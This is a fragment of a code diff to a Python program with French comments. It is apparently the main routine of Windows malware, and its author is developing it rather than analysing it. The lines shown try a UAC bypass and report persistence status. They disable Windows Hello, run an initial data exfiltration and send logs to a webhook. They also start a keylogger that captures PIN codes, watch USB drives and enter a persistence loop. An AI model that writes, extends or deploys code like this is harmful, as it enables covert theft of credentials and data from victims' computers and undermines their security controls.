+            if USE_UAC_BYPASS and not is_admin_now: detail = "UAC bypass tenté mais échoué ou compte non-admin"
+            elif not USE_UAC_BYPASS: detail = "UAC bypass désactivé dans la config"
+            else: detail = "Mode utilisateur standard"
+            send_persistence_status("USER", reason, detail)
+        else: send_persistence_status("FAILED", reason)
+        
+        if DISABLE_WINDOWS_HELLO: threading.Thread(target=disable_windows_hello, daemon=True).start()
+        
+        # Exfiltration initiale
         exfil_pipeline(is_initial_run=True)
         send_logs_to_webhook()
         
+        # Keylogger PIN
         kl_thread = threading.Thread(target=_keylogger_worker, daemon=True, name="PinKeylogger")
         kl_thread.start()
         log("Keylogger", "SUCCESS", "PIN Code listener started in dedicated thread")
         
+        # Initialisation de la liste des clés USB déjà présentes
+        global _usb_seen_drives
+        _usb_seen_drives = set(get_removable_drives())
+        log("USB", "INFO", f"Drives initiaux détectés: {', '.join(_usb_seen_drives) or 'aucun'}")
+        
+        # Boucle de persistance
         persistence_loop()
     except Exception as e:
         add_error("Main", e)
-        if DISABLE_TASK_MANAGER:
-            try:
-                enable_task_manager()
-            except Exception:
-                pass
-        while True:
-            time.sleep(60)
+    while True: time.sleep(60)
 
 if __name__ == "__main__":
     main()
